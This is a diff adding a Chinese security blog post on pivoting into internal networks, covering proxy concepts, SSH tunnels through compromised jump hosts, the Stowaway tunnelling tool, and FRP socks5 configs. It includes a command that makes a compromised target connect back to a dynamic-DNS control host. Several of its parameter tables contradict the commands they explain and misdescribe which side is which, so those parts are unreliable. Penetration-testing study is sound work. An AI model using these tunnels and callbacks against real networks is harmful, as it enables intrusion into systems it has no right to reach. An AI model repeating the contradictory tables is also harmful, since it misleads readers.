@@ -1,0 +1,171 @@
+{
+  "title": "内网代理搭建",
+  "date": "2025-06-14T17:53:11+08:00",
+  "lastmod": "2025-06-14T17:53:46+08:00",
+  "draft": false,
+  "url": "/2025/06/14/内网代理搭建/",
+  "wordpress_id": 540,
+  "wordpress_source": "https://sun1028.top/2025/06/14/%e5%86%85%e7%bd%91%e4%bb%a3%e7%90%86%e6%90%ad%e5%bb%ba/",
+  "description": "正向代理和反向代理 在计算机网络领域，代理服务器扮演着至关重要的角色，它在服务器与客户端之间充当中间人的角色， […]",
+  "categories": [
+    "Web"
+  ],
+  "tags": []
+}
+
+<h1 class="wp-block-heading">正向代理和反向代理</h1>
+<p class="wp-block-paragraph">在计算机网络领域，代理服务器扮演着至关重要的角色，它在服务器与客户端之间充当中间人的角色，有效地提高系统的安全性、性能和可扩展性 其中正向代理和反向代理是两种最为常见的代理方式</p>
+<p class="wp-block-paragraph">首先，什么是代理服务器呢？代理服务器就是一个位于客户端和目标服务器之间的中间服务器</p>
+<p class="wp-block-paragraph">换句话说：你不会直接访问目标网站，而是委托代理服务器去帮你访问的</p>
+<h2 class="wp-block-heading">代理服务器的分类</h2>
+<figure class="wp-block-table"><table class="has-fixed-layout"><thead><tr><th>类型</th><th>说明</th></tr></thead><tbody><tr><td><strong>正向代理</strong></td><td>用户 → 代理服务器 → 目标网站。用于访问外网、翻墙、隐藏身份</td></tr><tr><td><strong>反向代理</strong></td><td>用户 → 代理服务器 → 内部服务器。用于负载均衡、安全控制</td></tr><tr><td><strong>透明代理</strong></td><td>用户无感知，代理服务器悄悄转发请求</td></tr><tr><td><strong>高匿名代理</strong></td><td>完全隐藏用户身份，目标服务器看不到真实 IP</td></tr></tbody></table></figure>
+<p class="wp-block-paragraph">主要来讲讲正向代理和反向代理</p>
+<h1 class="wp-block-heading">正向代理</h1>
+<p class="wp-block-paragraph">正向代理是一种位于客户端和服务器之间的代理服务器，客户端将请求发送给正向代理，然后由代理服务器将请求转发给目标服务器。服务器将响应返回给代理服务器，再由代理服务器将响应转发给客户端。正向代理对客户端是透明的，客户端无需知道实际服务器的地址</p>
+<h2 class="wp-block-heading">作用</h2>
+<ul class="wp-block-list">
+<li>隐藏客户端身份</li>
+<li>访问控制</li>
+<li>缓存加速</li>
+</ul>
+<h1 class="wp-block-heading">反向代理</h1>
+<p class="wp-block-paragraph">反向代理是一种位于服务器和客户端之间的代理服务器。客户端将请求发送给反向代理，然后由代理服务器根据一定的规则将请求转发给后端服务器。后端服务器将响应返回给代理服务器，再由代理服务器将响应转发给客户端。反向代理对客户端是透明的，客户端无需知道实际服务器的地址,只需将反向代理当作目标服务器一样发送请求就可以</p>
+<h2 class="wp-block-heading">作用</h2>
+<p class="wp-block-paragraph">负载均衡</p>
+<p class="wp-block-paragraph">安全性增强：隐藏后端服务器的真实地址和端口，防止DDos攻击等</p>
+<p class="wp-block-paragraph">缓存优化</p>
+<h1 class="wp-block-heading">总结一下</h1>
+<p class="wp-block-paragraph">两者有什么区别呢</p>
+<p class="wp-block-paragraph">简单来说就是一句话：</p>
+<p class="wp-block-paragraph"><strong>正向代理（Forward Proxy）</strong>：<strong>客户端知道目标服务器，服务器不知道客户端是谁</strong></p>
+<p class="wp-block-paragraph"><strong>反向代理（Reverse Proxy）</strong>：<strong>客户端不知道真实服务器是谁，只和代理打交道</strong></p>
+<pre class="wp-block-preformatted">正向<br/>[你] → [正向代理] → [Google服务器]<br/>反向<br/>[用户] → [反向代理服务器] → [内部 Web 服务器集群]</pre>
+<p class="wp-block-paragraph">注意防火墙的出入规则</p>
+<h1 class="wp-block-heading">正向连接和反向连接</h1>
+<h2 class="wp-block-heading">正向连接</h2>
+<p class="wp-block-paragraph">所谓正向连接就是攻击机去连接靶机，条件网络没有防火墙拦截</p>
+<h2 class="wp-block-heading">反向连接</h2>
+<p class="wp-block-paragraph">反向连接就是靶机主动去连接攻击机，前提是目标机器出网（即目标主机能访问外部网络），同时控制端能监听端口，还要防火墙允许</p>
+<h1 class="wp-block-heading">端口转发和端口映射</h1>
+<p class="wp-block-paragraph"><strong>端口转发/端口映射</strong>是指：把访问某台设备的某个端口的请求，<strong>自动转发到局域网内其他设备的某个端口上</strong></p>
+<p class="wp-block-paragraph">举个简单的例子</p>
+<p class="wp-block-paragraph">你家有一台电脑，你运行了一个web服务（在内网 IP：192.168.1.100:8080），你想在公司访问它</p>
+<p class="wp-block-paragraph">但是你电脑在内网，公司访问不到</p>
+<p class="wp-block-paragraph">于是你在路由器上设置端口映射</p>
+<pre class="wp-block-preformatted">公网 IP: 1.2.3.4:5000 → 内网 IP: 192.168.1.100:8080</pre>
+<p class="wp-block-paragraph">那么公司只要访问</p>
+<pre class="wp-block-preformatted">http://1.2.3.4:5000</pre>
+<p class="wp-block-paragraph">就等于访问到了你的</p>
+<pre class="wp-block-preformatted">http://192.168.1.100:8080</pre>
+<h1 class="wp-block-heading">内网搭建</h1>
+<h1 class="wp-block-heading">利用SSH命令搭建ssh隧道</h1>
+<h2 class="wp-block-heading">单层ssh隧道搭建</h2>
+<p class="wp-block-paragraph">首先我画一个图给大家理解一下</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/06/image-20250614132902802.png"><img alt="" class="wp-image-541" data-original="/wp-content/uploads/2025/06/image-20250614132902802.png" decoding="async" height="482" loading="lazy" sizes="auto, (max-width: 739px) 100vw, 739px" src="/wp-content/uploads/2025/06/image-20250614132902802.png" width="739"/></div></figure>
+<p class="wp-block-paragraph">攻击机无法直接访问内网的web服务，但是已经控制了一个靶机，所以我们可以借助这个可控的靶机作为跳板，让攻击机可以直接访问到内网的web服务，然后展开内网渗透</p>
+<pre class="wp-block-preformatted">ssh -L 8888:内网Web服务IP:80 user@跳板机IP</pre>
+<ul class="wp-block-list">
+<li><code>-L</code>：本地转发</li>
+<li><code>8888</code>：本地攻击者监听的端口</li>
+<li><code>内网Web服务IP:80</code>：跳板机上可以访问的目标地址</li>
+<li><code>user@跳板机IP</code>：你控制的那台跳板机</li>
+</ul>
+<p class="wp-block-paragraph">实际就是</p>
+<p class="wp-block-paragraph">你的本地 → 跳板机 → 内网Web服务:80</p>
+<h2 class="wp-block-heading">多层SSH隧道搭建</h2>
+<p class="wp-block-paragraph">接着来张图</p>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/06/image-20250614134258502-1024x509.png"><img alt="" class="wp-image-542" data-original="/wp-content/uploads/2025/06/image-20250614134258502-1024x509.png" decoding="async" height="509" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/06/image-20250614134258502-1024x509.png" width="1024"/></div></figure>
+<p class="wp-block-paragraph">可控服务器我们有两个，一个表层一个深层</p>
+<p class="wp-block-paragraph">典型的三层结构</p>
+<pre class="wp-block-preformatted">[攻击者（公网）]<br/>   ↓ SSH<br/>[跳板机A（第一跳，DMZ区）]<br/>   ↓ SSH<br/>[跳板机B（第二跳，内网）]<br/>   ↓ HTTP<br/>[内网Web服务器]</pre>
+<p class="wp-block-paragraph">通过多跳SSH打通路径</p>
+<pre class="wp-block-preformatted">第一步：<br/>ssh -L 9999:跳板机B:22 user@跳板机A<br/>第二步：<br/>ssh -L 8888:内网Web:80 -p 9999 user@localhost</pre>
+<p class="wp-block-paragraph">这样就能访问到最深处的内网服务了</p>
+<pre class="wp-block-preformatted">http://localhost:8888</pre>
+<h1 class="wp-block-heading">Stowaway搭建内网代理</h1>
+<p class="wp-block-paragraph">工具地址：<a href="https://github.com/ph4ntonn/Stowaway">https://github.com/ph4ntonn/Stowaway</a></p>
+<p class="wp-block-paragraph">用法可以直接看手册</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/06/image-20250614135424219.png"><img alt="" class="wp-image-543" data-original="/wp-content/uploads/2025/06/image-20250614135424219.png" decoding="async" height="587" loading="lazy" sizes="auto, (max-width: 828px) 100vw, 828px" src="/wp-content/uploads/2025/06/image-20250614135424219.png" width="828"/></div></figure>
+<p class="wp-block-paragraph">命令看不懂可以自己去研究</p>
+<h2 class="wp-block-heading">反向代理</h2>
+<p class="wp-block-paragraph">如果想用Windows作服务器使</p>
+<pre class="wp-block-preformatted">.\windows_x64_admin.exe -l 5555 -s 123</pre>
+<p class="wp-block-paragraph">靶机上运行</p>
+<pre class="wp-block-preformatted">./linux_x64_agent -c 1055482vbac75.vicp.fun:21413 -s 123 --reconnect 8</pre>
+<p class="wp-block-paragraph">本地收到</p>
+<pre class="wp-block-preformatted">use 0<br/>socks 1234</pre>
+<p class="wp-block-paragraph"><strong>攻击机 → 多层节点 → 目标主机</strong> 的透明访问路径，非常适合深度渗透或内网漫游</p>
+<figure class="wp-block-table"><table class="has-fixed-layout"><thead><tr><th>命令示例</th><th>作用</th></tr></thead><tbody><tr><td><code>list</code></td><td>查看当前已连接的所有节点（显示编号和IP）</td></tr><tr><td><code>use 0</code></td><td>切换控制目标为编号为 <code>0</code> 的节点</td></tr><tr><td><code>back</code></td><td>回到上一级节点控制界面（退出当前 use 的节点）</td></tr></tbody></table></figure>
+<p class="wp-block-paragraph"><strong>说明</strong>：Stowaway 使用类似“树状结构”的控制方式，<code>use</code> 切换控制焦点，<code>back</code> 返回</p>
+<h2 class="wp-block-heading">主控端</h2>
+<figure class="wp-block-table"><table class="has-fixed-layout"><thead><tr><th>参数</th><th>含义</th><th>示例</th></tr></thead><tbody><tr><td><code>-m</code></td><td>以“主控端”模式运行</td><td><code>./stowaway -m -l 9999</code></td></tr><tr><td><code>-l &lt;port&gt;</code></td><td>指定监听端口</td><td>监听 9999 端口</td></tr><tr><td><code>-s</code></td><td>使用 TLS 加密通信（可选）</td><td><code>./stowaway -m -l 9999 -s</code></td></tr></tbody></table></figure>
+<h2 class="wp-block-heading">被控端</h2>
+<figure class="wp-block-table"><table class="has-fixed-layout"><thead><tr><th>参数</th><th>含义</th><th>示例</th></tr></thead><tbody><tr><td><code>-c</code></td><td>以“被控端”模式运行</td><td>表示是客户端</td></tr><tr><td><code>-t &lt;ip&gt;</code></td><td>指定主控端的 IP 地址</td><td><code>-t 1.2.3.4</code></td></tr><tr><td><code>-p &lt;port&gt;</code></td><td>指定主控端监听的端口</td><td><code>-p 9999</code></td></tr><tr><td><code>-s</code></td><td>开启 TLS 加密连接（可选）</td><td><code>-s</code></td></tr></tbody></table></figure>
+<p class="wp-block-paragraph">也是分正反向代理去搭建的通信</p>
+<h2 class="wp-block-heading">正向代理</h2>
+<p class="wp-block-paragraph">靶机上运行</p>
+<pre class="wp-block-preformatted">./linux_x64_agent -l 8888 -s 123</pre>
+<p class="wp-block-paragraph">本机运行</p>
+<pre class="wp-block-preformatted">.\windows_x64_admin.exe -c 192.xxx.xxx.xxx:8888 -s 123</pre>
+<figure class="wp-block-table"><table class="has-fixed-layout"><thead><tr><th>部分</th><th>含义</th></tr></thead><tbody><tr><td><code>.\windows_x64_admin.exe</code></td><td>这是 Stowaway 的 Windows 被控端程序，64 位，具有管理员权限的版本</td></tr><tr><td><code>-c</code></td><td>表示以 <strong>Client 模式（被控端）</strong> 启动</td></tr><tr><td><code>xxx.xxx.xxx.xxx:9999</code></td><td>目标控制端的 IP 和端口，表示该客户端将主动连接 <strong>192.168.180.95 的 9999 端口</strong>（主控监听端口）</td></tr><tr><td><code>-s 123</code></td><td>这里的 <code>-s</code> 是用于<strong>设置连接密码/密钥</strong>（根据版本不同也可能代表 TLS 开关），<code>123</code> 是密码或密钥</td></tr></tbody></table></figure>
+<h1 class="wp-block-heading">多层代理</h1>
+<p class="wp-block-paragraph">服务器运行</p>
+<pre class="wp-block-preformatted">./linux_x64_admin -l 1234 -s 123</pre>
+<p class="wp-block-paragraph">靶机运行</p>
+<pre class="wp-block-preformatted">./linux_x64_agent -c 控制端ip:1234 -s 123 --reconnect 8</pre>
+<p class="wp-block-paragraph">建立连接后运行</p>
+<pre class="wp-block-preformatted">use 0<br/>listen<br/>1<br/>1234</pre>
+<p class="wp-block-paragraph">相当于在VPS1建立了一个监听1234端口的连接</p>
+<p class="wp-block-paragraph">然后用VPS2连接VPS1的1234端口</p>
+<pre class="wp-block-preformatted">./linux_x64_agent -c VPS1:1234 -s 123 --reconnect 8</pre>
+<pre class="wp-block-preformatted">use 1<br/>socks 5555</pre>
+<p class="wp-block-paragraph">控制端看见新节点node 1加入，这个就是经过VPS1代理的VPS2，选择use 1，socks 5555即可在控制端5555端口建立socks5代理</p>
+<h1 class="wp-block-heading">FRP代理搭建</h1>
+<p class="wp-block-paragraph">官方文档：<a href="https://gofrp.org/zh-cn/docs/">https://gofrp.org/zh-cn/docs/</a></p>
+<h2 class="wp-block-heading">frp 是什么？</h2>
+<p class="wp-block-paragraph">frp 是一款高性能的反向代理应用，专注于内网穿透。它支持多种协议，包括 TCP、UDP、HTTP、HTTPS 等，并且具备 P2P 通信功能。使用 frp，您可以安全、便捷地将内网服务暴露到公网，通过拥有公网 IP 的节点进行中转</p>
+<h2 class="wp-block-heading">FRP工具原理</h2>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/06/image-20250614171825877.png"><img alt="" class="wp-image-544" data-original="/wp-content/uploads/2025/06/image-20250614171825877.png" decoding="async" height="722" loading="lazy" sizes="auto, (max-width: 822px) 100vw, 822px" src="/wp-content/uploads/2025/06/image-20250614171825877.png" width="822"/></div></figure>
+<h3 class="wp-block-heading">实现原理</h3>
+<p class="wp-block-paragraph">frp主要由客户端（frpc）和服务器（frps）</p>
+<p class="wp-block-paragraph">客户端通常部署在需要穿透的内网服务所在的机器上</p>
+<p class="wp-block-paragraph">而客户端部署在需要穿透的内网服务所在的机器上</p>
+<p class="wp-block-paragraph">内网服务由于没有公网IP，不能被非局域网内的其他用户访问，隐藏用户通过访问服务端的frps，由frp负责根据请求的端口或其它信息连接内网机器，实现内网通信</p>
+<h2 class="wp-block-heading">使用</h2>
+<h2 class="wp-block-heading">toml配置版本</h2>
+<h3 class="wp-block-heading">公网服务器部署frp</h3>
+<p class="wp-block-paragraph">因为frp的插件很多，这里我们用socks5插件，来创建Socks5代理服务</p>
+<pre class="wp-block-preformatted">tar -xf frp_0.54.0_linux_amd64.tar.gz<br/>mv frp_0.54.0_linux_amd64 frp<br/>cd frp</pre>
+<p class="wp-block-paragraph">修改配置（这个配置具体要看你用的事什么配置形式的，以下给出toml和ini的）</p>
+<pre class="wp-block-preformatted">vim frps.toml<br/>#服务绑定的IP与端口<br/>bindAddr = "0.0.0.0"<br/>bindPort = 7000<br/>#web dashboard配置<br/>webServer.addr = "0.0.0.0"<br/>webServer.port = 7500<br/>webServer.user = "admin"<br/>webServer.password = "admin"<br/>#启用prometheus监控指标<br/>enablePrometheus = true<br/>#token权限验证，需与客户端配置一致<br/>auth.method = "token"<br/>auth.token = "123456"<br/>#日志配置<br/>log.to = "/app/frp/logs/frps.log"<br/>log.level = "info"<br/>log.maxDays = 3</pre>
+<p class="wp-block-paragraph">接下来创建日志目录</p>
+<pre class="wp-block-preformatted">mkdir /app/frp/logs</pre>
+<p class="wp-block-paragraph">启动服务（多种启动方式）</p>
+<pre class="wp-block-preformatted">#命令行方式启动<br/>./frps -c ./frps.toml<br/><br/>#后台启动<br/>nohup ./frps -c ./frps.toml &amp;&gt; /dev/null &amp;<br/><br/>#使用systemd方式启动<br/>##准备启动文件<br/>vim /etc/systemd/system/frps.service<br/>[Unit]<br/># 服务名称，可自定义<br/>Description = frp server<br/>After = network.target syslog.target<br/>Wants = network.target<br/><br/>[Service]<br/>Type = simple<br/># 启动frps的命令，需修改为您的frps的安装路径<br/>ExecStart = /app/frp/frps -c /app/frp/frps.toml<br/><br/>[Install]<br/>WantedBy = multi-user.target<br/>##启动服务<br/>systemctl daemon-reload<br/>systemctl start frps</pre>
+<h3 class="wp-block-heading">内网服务器部署frp</h3>
+<p class="wp-block-paragraph">上传安装包解压</p>
+<pre class="wp-block-preformatted">tar -xf frp_0.54.0_linux_amd64.tar.gz<br/>mv frp_0.54.0_linux_amd64 frp<br/>cd frp</pre>
+<p class="wp-block-paragraph">创建日志存储目录</p>
+<pre class="wp-block-preformatted">mkdir logs conf.d</pre>
+<p class="wp-block-paragraph">修改配置</p>
+<pre class="wp-block-preformatted">#注意是frpc.toml文件，服务器是frps.toml<br/>vim frpc.toml<br/>#配置公网服务器上frp服务的IP与端口<br/>serverAddr = "x.x.x.x"<br/>serverPort = 7000<br/>#web dashboard配置<br/>webServer.addr = "0.0.0.0"<br/>webServer.port = 7400<br/>webServer.user = "admin"<br/>webServer.password = "admin"<br/>#日志配置<br/>log.to = "/app/frp/logs/frpc.log"<br/>log.level = "info"<br/>log.maxDays = 3<br/>#token权限验证，需与服务端配置一致<br/>auth.method = "token"<br/>auth.token = "123456"<br/>#代理配置，这里使用引用文件的方式<br/>includes = ["./conf.d/*.toml"]<br/><br/>在这你可以通过修改子配置文件 ，选择想用的代理方式<br/>比如socks5，那就需要修改或添加<br/>./conf.d/socks5.toml<br/>[[proxies]]<br/>name = "socks5_proxy"<br/>type = "tcp"<br/>remotePort = 8886<br/>plugin = "socks5"<br/>plugin_user = "youruser"<br/>plugin_passwd = "yourpass"<br/><br/><br/>#保存以上配置，然后添加代理配置<br/>vim ./conf.d/jenkins.toml<br/>[[proxies]]<br/>name = "jenkins"			#名称<br/>type = "tcp"				#代理类型<br/>localIP = "127.0.0.1"		#本地IP<br/>localPort = 8000			#内网服务监听的端口<br/>remotePort = 8500			#需要在公网服务器上监听的端口</pre>
+<p class="wp-block-paragraph">启动服务（多种启动方式）</p>
+<pre class="wp-block-preformatted">#命令行方式启动<br/>./frpc -c ./frpc.toml<br/><br/>#后台启动<br/>nohup ./frpc -c ./frpc.toml &amp;&gt; /dev/null &amp;<br/><br/>#使用systemd方式启动<br/>##准备启动文件<br/>vim /etc/systemd/system/frpc.service<br/>[Unit]<br/># 服务名称，可自定义<br/>Description = frp client<br/>After = network.target syslog.target<br/>Wants = network.target<br/><br/>[Service]<br/>Type = simple<br/># 启动frpc的命令，需修改为您的frpc的安装路径<br/>ExecStart = /app/frp/frpc -c /app/frp/frpc.toml<br/><br/>[Install]<br/>WantedBy = multi-user.target<br/>##启动服务<br/>systemctl daemon-reload<br/>systemctl start frpc</pre>
+<p class="wp-block-paragraph">公网服务器web界面：http://&lt;公网IP&gt;:7500</p>
+<h2 class="wp-block-heading">对应ini版本</h2>
+<p class="wp-block-paragraph">frps 只负责<strong>转发流量</strong>，它不需要也不运行 socks5 逻辑</p>
+<p class="wp-block-paragraph">其中frp作为反向代理工具较为稳定，但是依赖于配置文件，所以容易被溯源到</p>
+<p class="wp-block-paragraph">可用于端口映射或开通socks隧道</p>
+<p class="wp-block-paragraph">我这个是使用socks插件配置代理的ini配置</p>
+<p class="wp-block-paragraph"><code>frps.ini</code>文件</p>
+<pre class="wp-block-preformatted">bindPort = 7000</pre>
+<p class="wp-block-paragraph"><code>frpc.ini</code>文件</p>
+<pre class="wp-block-preformatted">[common]<br/>server_addr = xxxx.xxxx.xxxx.xxxx<br/>server_port = 7788<br/><br/>[socks_proxy1]<br/>type = tcp<br/>remote_port =8886<br/>plugin = socks5</pre>
+<p class="wp-block-paragraph">加上token更加安全</p>
+<p class="wp-block-paragraph">加token的版本</p>
+<p class="wp-block-paragraph"><code>frps.ini</code></p>
+<pre class="wp-block-preformatted">[common]<br/>bindPort = 7000<br/><br/># Token 验证<br/>auth.method = token<br/>auth.token = 123456    # 设置一个与客户端一致的 Token<br/><br/># 可选：启用 Web 管理界面，查看 frp 状态<br/># webServer.addr = "0.0.0.0"<br/># webServer.port = 7500<br/># webServer.user = "admin"<br/># webServer.password = "admin"<br/><br/># 日志配置<br/>log_file = ./frps.log<br/>log_level = info<br/>log_max_days = 3</pre>
+<p class="wp-block-paragraph"><code>frpc.ini</code></p>
+<pre class="wp-block-preformatted">[common]<br/>server_addr = xxxx.xxxx.xxxx.xxxx  # 公网服务器的 IP 地址<br/>server_port = 7000                 # 与服务端的端口保持一致<br/><br/># Token 验证，必须与服务端一致<br/>auth.method = token<br/>auth.token = 123456                # 设置与服务端一致的 Token<br/><br/># 日志配置<br/>log_file = ./frpc.log<br/>log_level = info<br/>log_max_days = 3<br/><br/>[socks_proxy1]<br/>type = tcp<br/>remote_port = 8886<br/>plugin = socks5</pre>
+<p class="wp-block-paragraph">其他搭建代理的方式后面还有更新~~~</p>
+
